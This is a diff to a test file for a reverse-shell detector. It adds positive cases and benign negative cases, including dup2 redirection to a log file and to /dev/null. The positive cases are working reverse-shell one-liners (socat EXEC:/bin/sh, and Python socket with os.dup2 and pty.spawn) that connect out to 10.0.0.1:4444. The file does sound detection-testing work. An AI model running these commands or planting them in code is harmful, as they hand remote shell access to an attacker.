@@ -41,9 +41,18 @@ POSITIVE_CASES: list[tuple[str, str]] = [
     ('ncat -c /bin/sh 10.0.0.1 4444', 'nc_reverse_shell'),
     # socat exec:sh|bash
     ('socat exec:sh|bash', 'socat_reverse_shell'),
+    # socat TCP:host:port EXEC:/bin/sh
+    ('socat TCP:host:4444 EXEC:/bin/sh', 'socat_reverse_shell'),
+    # socat TCP4 with pty options and quoted shell
+    ('socat TCP4:10.0.0.1:4444 EXEC:"/bin/bash -li",pty,stderr,setsid,sigint,sane', 'socat_reverse_shell'),
     # Python socket+subprocess+os reverse shell one-liner
     (
         'python -c \'import socket,subprocess,os;s=socket.socket();s.connect(("10.0.0.1",4444));os.dup2(s,0);os.dup2(s,1);os.dup2(s,2);p=subprocess.call(["/bin/bash","-i"])\'',
+        'python_reverse_shell',
+    ),
+    # Python3 socket + os.dup2 + pty.spawn("sh")
+    (
+        'python3 -c \'import socket,os,pty;s=socket.socket();s.connect(("10.0.0.1",4444));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("sh")\'',
         'python_reverse_shell',
     ),
     # Perl reverse shell
@@ -95,6 +104,12 @@ NEGATIVE_CASES: list[str] = [
     'wget -q https://example.com/x.sh',
     # python socket server (dev use) - no reverse shell pattern
     'python -c \'import socket; s=socket.socket(); s.bind(("0.0.0.0",8080)); s.listen(1)\'',
+    # normal Python log redirection to a local file (no socket)
+    "python3 -c 'import os; log=open(\"/tmp/app.log\",\"a\"); os.dup2(log.fileno(),1); os.dup2(log.fileno(),2)'",
+    # python daemon-style stdio redirection to /dev/null (no socket)
+    "python -c 'import os; fd=os.open(\"/dev/null\", os.O_RDWR); os.dup2(fd,0); os.dup2(fd,1); os.dup2(fd,2)'",
+    # text mentioning python/socket/dup2 is not a reverse shell command
+    "echo 'python socket os.dup2 example'",
     # echo command
     'echo hello world',
     # ifconfig
